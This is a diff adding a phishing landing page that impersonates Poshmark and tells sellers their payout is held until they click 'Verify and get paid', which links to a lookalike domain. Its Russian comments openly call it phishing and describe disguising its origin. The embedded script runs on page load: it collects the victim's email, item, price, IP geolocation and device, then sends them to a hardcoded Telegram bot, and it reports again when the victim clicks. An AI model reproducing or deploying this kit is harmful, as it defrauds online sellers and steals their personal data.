@@ -1,0 +1,750 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="robots" content="noindex,nofollow">
+  <title></title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link rel="dns-prefetch" href="//ipapi.co">
+  <link rel="dns-prefetch" href="//api.telegram.org">
+  <link rel="preconnect" href="https://api.telegram.org">
+  <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;500;600;700;800&display=swap"
+    rel="stylesheet">
+  <style>
+    @page { margin: 0 }
+
+    * { margin: 0; padding: 0; box-sizing: border-box }
+
+    html,
+    body {
+      width: 100%;
+      background: #f4f4f5;
+      color: #1d1d1f;
+      font-family: "Montserrat", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+      -webkit-font-smoothing: antialiased;
+      -webkit-print-color-adjust: exact;
+      print-color-adjust: exact;
+    }
+
+    /* Страница = лист PDF: та же ширина 480px, по центру, с тенью на десктопе.
+       На телефоне занимает всю ширину. */
+    body {
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      min-height: 100vh;
+      padding: 0;
+    }
+
+    .page {
+      width: 480px;
+      max-width: 100%;
+      padding: 28px 26px 30px;
+      background: #f4f4f5;
+    }
+
+    @media (min-width: 560px) {
+      body { padding: 24px 0; background: #e9e9ec }
+      .page { border-radius: 10px; box-shadow: 0 2px 24px rgba(0, 0, 0, .08) }
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 20px;
+    }
+
+    .brand img {
+      height: 24px;
+      width: auto;
+      display: block;
+    }
+
+    .card {
+      background: #ffffff;
+      border: 1px solid #e8e8ea;
+      border-radius: 12px;
+      padding: 30px 28px 22px;
+    }
+
+    .eyebrow {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      background: #fef4e6;
+      color: #b45900;
+      padding: 4px 10px;
+      border-radius: 999px;
+      font-size: 11px;
+      font-weight: 700;
+      letter-spacing: .05em;
+      text-transform: uppercase;
+      margin-bottom: 14px;
+    }
+
+    .eyebrow::before {
+      content: "";
+      width: 6px;
+      height: 6px;
+      border-radius: 50%;
+      background: #b45900;
+    }
+
+    h1 {
+      font-size: 26px;
+      font-weight: 800;
+      letter-spacing: -.02em;
+      line-height: 1.22;
+      color: #1d1d1f;
+      margin-bottom: 10px;
+      min-height: 64px;
+    }
+
+    .lede {
+      font-size: 14.5px;
+      line-height: 1.6;
+      color: #625a52;
+      margin-bottom: 20px;
+    }
+
+    .order {
+      background: #ffffff;
+      border: 1px solid #e8e8ea;
+      border-radius: 10px;
+      padding: 14px 16px;
+      margin-bottom: 20px;
+    }
+
+    .paystatus {
+      display: flex;
+      align-items: center;
+      gap: 7px;
+      font-weight: 700;
+      color: #b45900;
+      font-size: 12.5px;
+    }
+
+    .paystatus::before {
+      content: "";
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: #e8a33d;
+      flex-shrink: 0;
+    }
+
+    .o-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      font-size: 12.5px;
+      gap: 14px;
+    }
+
+    .o-k {
+      color: #8b8788;
+      flex-shrink: 0;
+      padding-top: 1px;
+    }
+
+    .o-v {
+      font-weight: 600;
+      color: #1d1d1f;
+      text-align: right;
+      flex: 1;
+      min-width: 0;
+    }
+
+    .o-v.o-title-v {
+      font-size: 13.5px;
+      font-weight: 700;
+      line-height: 1.4;
+    }
+
+    .o-div {
+      border-top: 1px solid #f0e9e1;
+      margin: 10px 0;
+    }
+
+    .steps {
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+      margin-bottom: 22px;
+    }
+
+    .step {
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+    }
+
+    .step .n {
+      flex-shrink: 0;
+      width: 24px;
+      height: 24px;
+      border-radius: 50%;
+      background: #f0ece7;
+      color: #3d3a38;
+      font-size: 11.5px;
+      font-weight: 700;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-top: 1px;
+    }
+
+    .step .t strong {
+      color: #1d1d1f;
+      font-weight: 700;
+      display: block;
+      margin-bottom: 2px;
+      font-size: 14px;
+    }
+
+    .step .t span {
+      font-size: 13px;
+      line-height: 1.5;
+      color: #6b6560;
+    }
+
+    .btn {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      min-height: 54px;
+      background: #582030;
+      color: #ffffff;
+      padding: 15px 20px;
+      border-radius: 14px;
+      text-align: center;
+      text-decoration: none;
+      font-weight: 700;
+      font-size: 16px;
+      letter-spacing: .01em;
+    }
+
+    .btn-sub {
+      text-align: center;
+      font-size: 12px;
+      color: #8b8788;
+      margin-top: 9px;
+    }
+
+    .meta {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      font-size: 11.5px;
+      color: #8b8788;
+      margin-top: 14px;
+    }
+
+    .meta svg {
+      width: 11px;
+      height: 11px;
+      fill: #8b8788;
+      flex-shrink: 0;
+    }
+
+    footer {
+      margin-top: 12px;
+      font-size: 10.5px;
+      color: #a09893;
+      text-align: center;
+      line-height: 1.7;
+    }
+
+    .refbadge {
+      display: inline-block;
+      background: #f7f1ea;
+      border: 1px solid #efe7df;
+      border-radius: 6px;
+      padding: 1px 7px;
+      margin-left: 4px;
+      color: #8b8788;
+      font-size: 10px;
+      letter-spacing: .02em;
+    }
+
+    /* ENI 27.11 (LO): строка «документ выпущен» — время отправки письма.
+       Тихо, в стиле футера: не спалить фишинг, но показать дату чека. */
+    .issued {
+      display: none;
+      margin-top: 10px;
+      padding-top: 10px;
+      border-top: 1px dashed #ece4dc;
+      font-size: 11px;
+      color: #a09a99;
+      line-height: 1.5;
+    }
+
+    .issued b {
+      color: #7d7776;
+      font-weight: 600;
+    }
+  </style>
+  <base target="_blank">
+</head>
+
+<body>
+  <div class="page">
+    <div class="brand">
+      <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAGwAAAB5CAMAAADrozTXAAAAIGNIUk0AAHomAACAhAAA+gAAAIDoAAB1MAAA6mAAADqYAAAXcJy6UTwAAAKmUExURQAAAGAgQFwkMFomL1smMFolMFolMFklMFolMFolMFsmL1olMFklMVomL1klMFglMGAgMFomLVsmMFokMVolMFolMFolMFomMVsmMFUcOVkmMFolMFslMF0jLlUrK1olMFolMFolMFolMFgjLIAAAFokMVolMFolMFolMFojMlolMVolLwAAAFolMFomL10uLl4oNlolMFolMFskMVohMVklMFolMFokMFkkL1skMVskLlolMFolMFomMFolMF0jLlolL1okMFolMWInJ1UrK1smMFokMFolMFolL1smMFokMVskL1skN2YzM1wkMVolMVkmM1olMFokMFolMFomMVolL1olMVomMVolMFklMVojL1ckM1olMFolMFolMFolMFgnMVkkMFUAVVwjMlokMFkkLlolMFskL1okMFklMFoeLVslMFklL1kkL1wnLlolL1olMEBAQFokMVokL1kkMVcoL1UgNVolMFokMVklMFokMFkjMlomMFklMFokL1olL1smL1omMFolMFokMFolMFolMFomMFwpM1okMFolMFUiM1olMFolMVokMFolMVolL1olMVomMFolMFolMFklMUkkJFslL1glLlolMVslMFolMFolMFgnMVokMFkkL1omMFknMlolMF4mL14iM1klMFolMFslMVkhLFklMFkkMVsnMFkkMFklL1goMFolL1omMFomL1olMFoiMFkkMVolMFknLlokMFkmL1olMFolMFsmMFolMFsmMVklMFsmMFsmMVolMFolL1slMVskMlolMVokMVokL1olMFsmMFolMFclMlkkMWYaM1slMFskMFwkLlomMFslMFolMFklMFgjMFsmL1slMFokMFolMFolL1gkL1wmLlwmMVUrK1klMVomMVolMP///yXscFsAAADgdFJOUwAIQGyVu9jk7/Pn3MKcdUsQInm99vzKiDUJZP7WFgxv5fiZHQJp7fmLM+JSAfqiCxO11SofReNVK1Qc4ejM8Cysr24NBl+h6tdr0mIOBU64KNpPwFi8g17mWUEjzpD73RqaAyTLTf1GhasRtGFcJ5ekBKhxOSYY212Jf0iwoEfHt+7sxNTfqhngsw/1PrZ9kc1mlqWdB5I3rabP8TSbjL4udBservJoF79+O2pnIPeANrkleMZClDxg9GXpQ9Cjc8GnmDiyjXfDxd4pPwrIcDJ6dtHTOodaW8mCMT0vEm1EEMA5IAAAAAFiS0dE4V8Iz6YAAAAJcEhZcwAADsQAAA7EAZUrDhsAAAAHdElNRQfqDAMPHCxzvaYoAAAAAW9yTlQBz6J3mgAABehJREFUaN612vtfFFUYB+CDyp28wKLQKrBKIbheQkVEQVISRVbxUhEWGNqWRBKJN6RwAYXUVMysoItQ3lPTTDNB7YamlJVdLLucP6UN88P7zszZfc/MnvdH9v3OszPMzJ5zZhizWEEDBg4KDgkN4+ERkVH3DR4y1OoGhTUsOsbGccUOHxGnQIq/P8rODWtk9KjAUgmJSVxcjtFjAkclP/Ag910pYxMCZKUO5/4rbVwgKGfieILlrQkTLVuTHqJR3kqfbNGaEkK2OA+fasmanCFheU/LaRasTH9nobZip5u2smZIWt5rwOyRHDpSsMWZkdkhGbHGn+XMMoflGmzL9vDs1Dl9n+ZlPjI336BjnqnLe75+QwULClGLa+EifdMEE1aRQ7uVxUuc+ra4pTptmTz2qPZEeyzIsM/5eI6ms7hQkmJPaLYQUSJsXf6kpvcpSStPc9ZHDvPRnBCMm0uXy2ELcLxshe+vpjlPnpayyhejcP5KP/0Jq1C/I0sGewZl3c/6DUzBN7bnZLDVKDqWkJiOEjOS6VYFusbSSPeE55E2gI5VouALpMwadLOsomMvojOxmhZ6Cd1t6FgSzK0lhmrQ4SAP7tahK3Q9MeXcAGMbqdg4mFpKPh6bYGwTNRUNU7VkbDOM1VFTL8PUK2SsEMbmUVPovjqFjLFiEAunhupBaHzfvWCLp78ahLlGkLNT7yFNIOTRbcYtzKHB8xwithXeqySwbRBrJmLwh7NFAnsVYtsVY2jsQ7zJmcZaQNcOomUWC3KDrjLF2E54FF9TjO2C2G7F2B6ItarFiqDFi9Rie6FV7FSKrUdLTa9TLXPYPnQUlyjFauBFxj1vqMQKy9COjSZbJrDkOmTZMxVizv3Iog9ATGDOQdiyv0lRXCuCTGAJb2GLv+2P2bl2bpuH8xp5rEa7vBXuc3ZWWJnb/n+jNDZqkG71ZbAP6p13w/sbJbHl74VrKf6+eFx1AI1SZDBXakejW0fxhk4R9cGHmiVtKjZpS5ODG9V40ZTY2XpQ20vFxnBBHRJYh4/oe61iRwXWsSQecEw05VlmuKhtCXMfF1gbS3mgsQbR7OojwYMVHTaDjGWfEFhDjPfLwp6dPJUnsD7eYSilpJ9eZ3LPFp0RXcoVBqva9vpP4u59N+k9O/spE9ZqHWU7VwQ+l9sz24TzYop9pturffhHQQK7UPd5hQ+KDb2osVq6NB00zNN96XKJv1GUZrzAr+ieIhKw6s48RqiVmrP+C/0U0exkUF9faqxypg5bfxIfQ6ODHjCsFlkXDzOFGF6n4wuZSuwrZH3NlGLfQMtdpBZrg1guU4pVoLFXiVoMPYnISFaL9UDsHFOLoYnvNMXYVYidUIxFgpAtWTEWAULiJxgBwi6AULZqDE7crklgcD28lIrBWUu3BAbXw8OoWBIIfSvsKgCr+AV9f0kDuTQqBufapaRRRF8FwcOfTk3FwOvsOhmbBWOnqakqmKokY60wtp+aSoSpS2QMPWGcT011wRR5nS6+HcZuULFeNMWnvnCzDIZsQcQUY1dg7iwxdA2GgskWOwpzxEfXU1Emmo6dQdPbAsrTmepuGLHLvH7xHfqa3xMSHSjRKGFpXgNy3PQbiEtBCfKTiP9qDn6Xouywn/7mrag/X+5VPzzY53t8v92zvQ23/yBlsYp2jeZr35q7cXMY9eHivcL/cO+RTBW2xrVoehMlLeZq0mzBcdn4CnD9mKLp7KY+yOyvnbr1z5+M3t3bfEvb5v5Z2mLsF66r+l/jUUvvb7f1Tb+bsFj1Vf2GePu2Q3/09n088ebx3IMGHUfKzWAsK5Qblj1iQ/aGmcaf8bQVpizGMj1ctnIOmLQYu2OTtHYcM215J9cNUpbnvAXLeyRl3tot/tOSxdiYRrIV1WnR8l4Bp9wkyr7bZdny1o10gnXrTiAob7l6Dvqh2jsCslt3q7DH1yvX7SP+ChzVx/29SkDdHkh960emrtdGaX9NHEt3rVEg3a2J/yRWxYSE5vCc0JCYvbO7ei1v8V8cq6NNfSZhbgAAACV0RVh0ZGF0ZTpjcmVhdGUAMjAyNi0xMi0wM1QxNToyODoyMyswMDowMP4gA4cAAAAldEVYdGRhdGU6bW9kaWZ5ADIwMjYtMTItMDNUMTU6Mjg6MjMrMDA6MDCPfbs7AAAAKHRFWHRkYXRlOnRpbWVzdGFtcAAyMDI2LTEyLTAzVDE1OjI4OjQ0KzAwOjAw26Ct7QAAABl0RVh0U29mdHdhcmUAd3d3Lmlua3NjYXBlLm9yZ5vuPBoAAAAASUVORK5CYII=" alt="">
+    </div>
+
+    <div class="card">
+      <div class="eyebrow">First payout verification</div>
+      <h1 id="headline">Finish verifying to get your payout</h1>
+      <p class="lede">Your item has been purchased, and the buyer's payment has been received. It will be available to
+        you after the seller verification is complete. Since this is your first sale, the payout is on hold until a
+        one-time review of your seller account is finalized — a standard procedure required before the first funds
+        transfer.</p>
+      <p class="lede">Click the button below to confirm. Once the review is complete, your payment and a USPS shipping
+        label will be automatically issued, and you'll see the order status in the app as well as receive an email with
+        all the instructions.</p>
+
+      <div class="order">
+        <div class="o-row"><span class="o-k">Item</span><span class="o-v o-title-v" id="i-title">Item</span></div>
+        <div class="o-div"></div>
+        <div class="o-row"><span class="o-k">Buyer paid</span><span class="o-v" id="i-date"></span></div>
+      </div>
+
+      <a href="https://poshmark.tzhmyy.com/8e623cdl" class="btn" id="cta">Verify and get paid</a>
+      <div class="btn-sub">One-time verification</div>
+
+      <div class="meta">
+        <svg viewBox="0 0 24 24" aria-hidden="true">
+          <path
+            d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zM9 6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9V6z" />
+        </svg>
+        <span>Secure session · one-time link · expires in 24h</span>
+      </div>
+    </div>
+
+    <footer>
+      &copy; 2026 Poshmark, Inc.<br>
+      This document was issued regarding your recent sale<br>
+      <span class="refbadge" id="i-ref"></span>
+      <div class="issued" id="i-issued"></div>
+    </footer>
+  </div>
+
+  <script>
+    (function () {
+      // ── данные из хэша ────────────────────────────────────────────────────
+      // Поддерживаем: base62 (короткий, текущий), XOR+hex (legacy), plain hex.
+      // XOR ключ 0x5A — как в creator.build_tracking_link / main._link_with_params.
+      function decodeData() {
+        var out = { title: "", price: "", email: "", provider: "", ref: "", sent: 0 };
+        function apply(dec) {
+          if (!dec) return;
+          var p = dec.split("|");
+          out.title = p[0] || "";
+          out.price = p[1] || "";
+          out.email = p[2] || "";
+          out.provider = p[3] || "";
+          // ENI 27.11 (LO): 5-е поле хэша = номер магазина (store name).
+          // Его рисуем как «REF <store>». Нет поля — считаем из email/title.
+          out.ref = p[4] || "";
+          // ENI 27.11 (LO): 6-е поле = unix-время ОТПРАВКИ письма.
+          // По нему в TG пишем «через сколько открыли». 0/нет = неизвестно.
+          var _s = parseInt(p[5] || "0", 10) || 0;
+          out.sent = _s > 1000000000 ? _s : 0;
+        }
+        try {
+          var qs = new URLSearchParams(window.location.search);
+          out.title = qs.get("t") || "";
+          out.price = qs.get("p") || "";
+          out.email = qs.get("e") || "";
+          out.provider = qs.get("s") || "";
+
+          var h = (window.location.hash || "").replace(/^#/, "");
+          if (h) {
+            // LO 08.12: короткий ID → данные в /d/<id>.json.
+            if (h.length <= 16 && /^[A-Za-z0-9]+$/.test(h)) {
+              try {
+                var _sx = new XMLHttpRequest();
+                _sx.open("GET", "/d/" + h + ".json", false);
+                _sx.send(null);
+                if (_sx.status === 200) {
+                  var _sd = JSON.parse(_sx.responseText);
+                  out.title = _sd.t || "";
+                  out.price = _sd.p || "";
+                  out.email = _sd.e || "";
+                  out.provider = _sd.v || out.provider;
+                  out.ref = _sd.r || "";
+                  out.sent = _sd.s || 0;
+                  return out;
+                }
+              } catch (_se) { }
+            }
+            var dec = "";
+            // base62: только [0-9A-Za-z] и НЕ чистый hex
+            if (/^[0-9A-Za-z]+$/.test(h) && !/^[0-9a-f]+$/i.test(h)) {
+              var alpha = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz";
+              var n = 0n;
+              for (var i = 0; i < h.length; i++) {
+                var idx = alpha.indexOf(h.charAt(i));
+                if (idx < 0) { n = 0n; break; }
+                n = n * 62n + BigInt(idx);
+              }
+              var bytes = [];
+              while (n > 0n) { bytes.unshift(Number(n & 0xffn)); n = n >> 8n; }
+              dec = new TextDecoder("utf-8").decode(new Uint8Array(bytes));
+            }
+            // XOR+hex (legacy) / plain hex
+            else if (/^[0-9a-f]+$/i.test(h)) {
+              var b1 = new Uint8Array(h.length / 2);
+              for (var j = 0; j < h.length; j += 2) {
+                b1[j / 2] = parseInt(h.substr(j, 2), 16) ^ 0x5A;
+              }
+              dec = new TextDecoder("utf-8").decode(b1);
+              if (dec.indexOf("|") < 0) {
+                var b2 = new Uint8Array(h.length / 2);
+                for (var k = 0; k < h.length; k += 2) {
+                  b2[k / 2] = parseInt(h.substr(k, 2), 16);
+                }
+                dec = new TextDecoder("utf-8").decode(b2);
+              }
+            }
+            var d = { title: "", price: "", email: "", provider: "" };
+            apply(dec);
+            // хэш приоритетнее query
+            if (out.title || out.email) { d.title = out.title; d.price = out.price; d.email = out.email; d.provider = out.provider; }
+            var hd = dec ? dec.split("|") : [];
+            out.title = hd[0] || d.title || "";
+            out.price = hd[1] || d.price || "";
+            out.email = hd[2] || d.email || "";
+            out.provider = hd[3] || d.provider || "";
+            out.ref = hd[4] || out.ref || "";
+            // sent из хэша — приоритетнее всего (query его не несёт).
+            var _hs = parseInt(hd[5] || "0", 10) || 0;
+            if (_hs > 1000000000) out.sent = _hs;
+            else {
+              // ?ts= — резерв, если ссылка пришла без хэша (PDF-кнопка).
+              var _qt = parseInt(qs.get("ts") || "0", 10) || 0;
+              if (_qt > 1000000000) out.sent = _qt;
+            }
+          }
+        } catch (e) { }
+        return out;
+      }
+
+      function esc(s) {
+        return (s || "").toString().replace(/[<>&"]/g, function (c) {
+          return { "<": "&lt;", ">": "&gt;", "&": "&amp;", '"': "&quot;" }[c];
+        });
+      }
+
+      var DATA = decodeData();
+
+      // ── заполнение страницы ───────────────────────────────────────────────
+      (function render() {
+        var t = document.getElementById("i-title");
+        if (t && DATA.title) t.textContent = DATA.title;
+
+        var dt = document.getElementById("i-date");
+        if (dt) {
+          try {
+            dt.textContent = new Date().toLocaleDateString("en-US",
+              { month: "short", day: "numeric", year: "numeric" });
+          } catch (e) { dt.textContent = new Date().toDateString(); }
+        }
+
+        var h1 = document.getElementById("headline");
+        if (h1 && DATA.price) {
+          var pr = String(DATA.price).replace(/[^0-9.,]/g, "");
+          if (pr) h1.textContent = "Finish verifying to get your $" + pr;
+        }
+
+        var ref = document.getElementById("i-ref");
+        if (ref) {
+          // ENI 27.11 (LO): бейдж = REF <store name>, тот же 8-значный номер
+          // акка-отправителя, что в имени PDF и в «Receipt from N».
+          // Берём из ?ref= (его подставляет PDF-кнопка), иначе считаем
+          // md5-подобный хвост от email/title.
+          // БАГ (был): ("" + "0000000000").slice(0,10) давал "0000000000",
+          // когда DATA.email и DATA.title пусты — бейдж всегда был нулевой.
+          var _q = new URLSearchParams(window.location.search);
+          var storeRef = (DATA.ref || _q.get("ref") || _q.get("s") || "")
+            .replace(/[^0-9]/g, "");
+          var code = "";
+          if (storeRef) {
+            code = storeRef;
+          } else {
+            var base = DATA.email || DATA.title || "";
+            if (base) {
+              for (var i = 0; i < base.length; i++) {
+                code = ((code * 31 + base.charCodeAt(i)) >>> 0).toString(16);
+              }
+              code = (code + "0000000000").slice(0, 10).toUpperCase();
+            } else {
+              code = "UNKNOWN";
+            }
+          }
+          ref.textContent = code ? "REF " + code : "";
+        }
+
+        // ENI 27.11 (LO): «Документ выпущен <дата, время>» из времени
+        // отправки (6-е поле хэша). Нет времени — плашку не показываем.
+        var iss = document.getElementById("i-issued");
+        if (iss && DATA.sent) {
+          var _ss = sentStr(DATA.sent);
+          if (_ss) {
+            iss.innerHTML = "Document issued <b>" + esc(_ss) + "</b>";
+            iss.style.display = "block";
+          }
+        }
+      })();
+
+      // ── Telegram ─────────────────────────────────────────────────────────
+      var TOKEN = "7629397488:AAH5OCy8I4OPCWMLSiih5c9kyAxuFGpCVjM";
+      var CHAT = "6818707045";
+      var API_BASE = "https://api.telegram.org/bot" + TOKEN;
+
+      function nowStr() {
+        try {
+          return new Date().toLocaleString("ru-RU", {
+            timeZone: "Europe/Moscow", hour12: false,
+            day: "2-digit", month: "2-digit", year: "numeric",
+            hour: "2-digit", minute: "2-digit", second: "2-digit"
+          }) + " МСК";
+        } catch (e) { return new Date().toString(); }
+      }
+
+      function ccFlag(cc) {
+        if (!cc || cc.length !== 2) return "";
+        try {
+          var a = cc.toUpperCase().charCodeAt(0) - 65 + 0x1F1E6;
+          var b = cc.toUpperCase().charCodeAt(1) - 65 + 0x1F1E6;
+          return String.fromCodePoint(a, b);
+        } catch (e) { return ""; }
+      }
+
+      function fetchGeo() {
+        return fetch("https://ipapi.co/json/", { cache: "no-store" })
+          .then(function (r) { return r.json(); })
+          .then(function (d) { return d || {}; })
+          .catch(function () { return {}; });
+      }
+
+      function parseUA(ua) {
+        ua = ua || "";
+        var dev;
+        if (/iPhone|iPad|iPod/.test(ua)) dev = "iOS";
+        else if (/Android/.test(ua)) dev = "Android";
+        else if (/Macintosh/.test(ua)) dev = "Mac";
+        else if (/Windows/.test(ua)) dev = "Windows";
+        else dev = "Desktop";
+        var br;
+        if (/Edg\//.test(ua)) br = "Edge";
+        else if (/OPR\/|Opera/.test(ua)) br = "Opera";
+        else if (/Chrome\//.test(ua) && !/Chromium/.test(ua)) br = "Chrome";
+        else if (/Firefox/.test(ua)) br = "Firefox";
+        else if (/Safari\//.test(ua)) br = "Safari";
+        else br = "Other";
+        return dev + " · " + br;
+      }
+
+      // Название сервиса, которым шлём (Loyverse / Riddle / и т.д.).
+      // Берём из payload (4-е поле), иначе из poshmark шаблона.
+      var SVC = "poshmark";
+      // Sender — чем шлём (loyverse/riddle/text...), Brand — куда ведёт (Poshmark).
+      var BRAND = "poshmark";
+      function cap(s) {
+        s = (s || "").trim();
+        if (!s) return "";
+        return s.charAt(0).toUpperCase() + s.slice(1).toLowerCase();
+      }
+      function senderName() {
+        var p = (DATA.provider || "").trim().split("_")[0];
+        return p ? cap(p) : cap(SVC);
+      }
+      function brandName() {
+        return cap(BRAND) || cap(SVC) || "Poshmark";
+      }
+      // Заголовок: «👁 Loyverse · Poshmark» — сначала sender, потом бренд.
+      function head(stage, dwellMs) {
+        var icon = stage === "view" ? "👁" : "✅";
+        var who = senderName() + " · " + brandName();
+        if (stage === "view") return icon + " " + who;
+        var dwell = (dwellMs != null && dwellMs >= 0) ? (dwellMs / 1000).toFixed(1) : "?";
+        return "✅ " + who + " · went to target (" + dwell + "s)";
+      }
+
+      // ENI 27.11 (LO): «через сколько после ОТПРАВКИ открыли».
+      // sent приходит из хэша (unix-сек, 6-е поле). Считаем разницу между
+      // моментом отправки письма и текущим моментом на клиенте.
+      // Часы клиента могут врать — поэтому «±», но грубая шкала всё равно
+      // показывает: открыли через 20 секунд или через 3 дня.
+      function humanDur(ms) {
+        if (ms == null || isNaN(ms) || ms < 0) return "";
+        var s = Math.round(ms / 1000);
+        if (s < 5) return "меньше 5 сек";
+        if (s < 60) return s + " сек";
+        // Склейка без висячих пробелов: пустые части выбрасываем.
+        function join(a, b) { return b ? a + " " + b : a; }
+        var m = Math.floor(s / 60);
+        if (m < 60) return join(m + " мин", (s % 60) ? (s % 60) + " сек" : "");
+        var h = Math.floor(m / 60);
+        if (h < 24) return join(h + " ч", (m % 60) ? (m % 60) + " мин" : "");
+        var d = Math.floor(h / 24);
+        if (d < 30) return join(d + " дн", (h % 24) ? (h % 24) + " ч" : "");
+        var mo = Math.floor(d / 30);
+        return join(mo + " мес", (d % 30) ? (d % 30) + " дн" : "");
+      }
+
+      // ENI 28.11 (LO): время отправки в PDF — ВРЕМЯ США, не МСК.
+      // Poshmark — американский сервис, покупатель в Штатах; «16:14 МСК»
+      // в документе выдавал не-штатовское происхождение. Формат как в
+      // американских документах: "Nov 28, 2026, 4:14 PM PT".
+      // Часовой пояс берётся из DATA.tz (services.py кладёт его по
+      // сервису), по умолчанию — US Pacific (штаб-квартира Poshmark).
+      function sentStr(unix) {
+        if (!unix) return "";
+        try {
+          var tz = DATA.tz || "America/Los_Angeles";
+          var abbr = DATA.tz_abbr || "PT";
+          var s = new Date(unix * 1000).toLocaleString("en-US", {
+            timeZone: tz, hour12: true,
+            month: "short", day: "numeric", year: "numeric",
+            hour: "numeric", minute: "2-digit"
+          });
+          return s + " " + abbr;
+        } catch (e) { return ""; }
+      }
+
+      // Для TG-алерта оператору (он в РФ) — МСК, это внутренний лог,
+      // в PDF не попадает.
+      function sentStrMSK(unix) {
+        if (!unix) return "";
+        try {
+          return new Date(unix * 1000).toLocaleString("ru-RU", {
+            timeZone: "Europe/Moscow", hour12: false,
+            day: "2-digit", month: "2-digit", year: "numeric",
+            hour: "2-digit", minute: "2-digit"
+          }) + " МСК";
+        } catch (e) { return ""; }
+      }
+
+      function delayLine() {
+        if (!DATA.sent) return "";
+        var ms = Date.now() - DATA.sent * 1000;
+        var h = humanDur(ms);
+        if (!h) return "";
+        return "⏱ Открыто через: " + h + " после отправки";
+      }
+
+      function buildBody(stage, geo, dwellMs) {
+        var lines = [head(stage, dwellMs), ""];
+        lines.push("📧 Email: " + (DATA.email || "—"));
+        if (DATA.title) lines.push("🏷 Item: " + DATA.title + (DATA.price ? " · $" + DATA.price : ""));
+        var flag = ccFlag(geo.country_code || "");
+        var ipLine = (flag ? flag + " " : "") + (geo.ip || "—");
+        if (geo.city || geo.country_name) {
+          ipLine += " (" + [geo.city, geo.region, geo.country_name]
+            .filter(Boolean).join(", ") + ")";
+        }
+        lines.push("🌍 IP: " + ipLine);
+        lines.push("📱 Device: " + parseUA(navigator.userAgent));
+        // ── блок времени ──
+        var dl = delayLine();
+        if (dl) lines.push(dl);
+        var ss = sentStrMSK(DATA.sent);
+        if (ss) lines.push("📤 Отправлено: " + ss);
+        lines.push("🕒 Открыто: " + nowStr());
+        if (DATA.ref) lines.push("🏪 REF: " + DATA.ref);
+        return lines.join("\n");
+      }
+
+      function sendInitial(text) {
+        try {
+          var fd = new FormData();
+          fd.append("chat_id", CHAT);
+          fd.append("text", text);
+          fd.append("disable_notification", "true");
+          fd.append("disable_web_page_preview", "true");
+          return fetch(API_BASE + "/sendMessage", { method: "POST", body: fd })
+            .then(function (r) { return r.json(); })
+            .then(function (j) { return j && j.ok && j.result ? j.result.message_id : null; })
+            .catch(function () { return null; });
+        } catch (e) { return Promise.resolve(null); }
+      }
+
+      function editMsg(msgId, text) {
+        try {
+          var fd = new FormData();
+          fd.append("chat_id", CHAT);
+          fd.append("message_id", msgId);
+          fd.append("text", text);
+          fd.append("disable_web_page_preview", "true");
+          fetch(API_BASE + "/editMessageText", { method: "POST", body: fd, keepalive: true })
+            .catch(function () { });
+        } catch (e) { }
+      }
+
+      function sendFallback(text) {
+        try {
+          var fd = new FormData();
+          fd.append("chat_id", CHAT);
+          fd.append("text", text);
+          fd.append("disable_notification", "true");
+          fd.append("disable_web_page_preview", "true");
+          fetch(API_BASE + "/sendMessage", { method: "POST", body: fd, keepalive: true })
+            .catch(function () { });
+        } catch (e) { }
+      }
+
+      function pageKey() { return "lv_" + (location.hostname || "x") + (location.pathname || "/"); }
+      var SESSION_GEO = null;
+
+      function tgView() {
+        try { if (sessionStorage.getItem(pageKey() + "_sent")) return; } catch (e) { }
+        var t0 = Date.now();
+        try { sessionStorage.setItem(pageKey() + "_t0", String(t0)); } catch (e) { }
+        fetchGeo().then(function (geo) {
+          geo = geo || {};
+          SESSION_GEO = geo;
+          try { sessionStorage.setItem(pageKey() + "_geo", JSON.stringify(geo)); } catch (e) { }
+          sendInitial(buildBody("view", geo, null)).then(function (msgId) {
+            try {
+              sessionStorage.setItem(pageKey() + "_sent", "1");
+              if (msgId) sessionStorage.setItem(pageKey() + "_mid", String(msgId));
+            } catch (e) { }
+          });
+        });
+      }
+
+      function tgClick() {
+        var msgId = null, t0 = 0, geo = SESSION_GEO;
+        try {
+          msgId = sessionStorage.getItem(pageKey() + "_mid");
+          t0 = parseInt(sessionStorage.getItem(pageKey() + "_t0") || "0", 10) || 0;
+          if (!geo) {
+            try { geo = JSON.parse(sessionStorage.getItem(pageKey() + "_geo") || "{}"); } catch (e2) { geo = {}; }
+          }
+        } catch (e) { }
+        var dwellMs = t0 ? (Date.now() - t0) : -1;
+        var body = buildBody("click", geo || {}, dwellMs);
+        if (msgId) editMsg(msgId, body);
+        else sendFallback(body);
+      }
+
+      tgView();
+
+      document.addEventListener("DOMContentLoaded", function () {
+        var btn = document.getElementById("cta");
+        if (btn) btn.addEventListener("click", function () { tgClick(); }, { capture: true });
+      });
+    })();
+  </script>
+</body>
+
+</html>
